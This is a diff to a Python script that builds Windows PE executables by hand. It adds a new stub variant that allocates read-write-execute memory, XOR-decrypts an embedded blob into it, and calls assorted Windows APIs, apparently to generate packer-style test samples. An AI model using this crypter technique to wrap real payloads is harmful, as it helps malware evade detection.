@@ -56,6 +56,25 @@ def build_calls(blob_len, key=0x5A):
     c += b"\xFF\x15" + struct.pack("<I", iat(2))
     return bytes(c)
 
+def build_ignored(blob_len, key=0x5A):
+    c = bytearray()
+    c += b"\x6A\x00"
+    c += b"\xFF\x15" + struct.pack("<I", iat(0))
+    c += b"\x68" + struct.pack("<I", 0x8000)
+    c += b"\x6A\x00"
+    c += b"\x6A\x00"
+    c += b"\xFF\x15" + struct.pack("<I", iat(1))
+    c += b"\x68" + struct.pack("<I", 0x40)
+    c += b"\x68" + struct.pack("<I", 0x3000)
+    c += b"\x68" + struct.pack("<I", 0x1000)
+    c += b"\x68" + struct.pack("<I", 0)
+    c += b"\xFF\x15" + struct.pack("<I", iat(2))
+    c += b"\x89\xC7"
+    c += decrypt_loop(blob_len, key)
+    c += b"\x6A\x00"
+    c += b"\xFF\x15" + struct.pack("<I", iat(3))
+    return bytes(c)
+
 def idata_for(names):
     d = bytearray(0x200)
     struct.pack_into("<IIIII", d, 0x00, ILT_RVA, 0, 0, DLL_RVA, IAT_RVA)
@@ -108,4 +127,6 @@ blob = bytes(b ^ 0x5A for b in inner)
 open("crypt32-xor.exe", "wb").write(pe32(build_stub(len(inner)), blob, NAMES))
 CALLS = ["GetSystemTimeAsFileTime", "VirtualAlloc", "ExitProcess"]
 open("crypt32-calls.exe", "wb").write(pe32(build_calls(len(inner)), blob, CALLS))
+IGNORED = ["SetUnhandledExceptionFilter", "VirtualFree", "VirtualAlloc", "ExitProcess"]
+open("crypt32-ignored.exe", "wb").write(pe32(build_ignored(len(inner)), blob, IGNORED))
 print("written", len(inner))
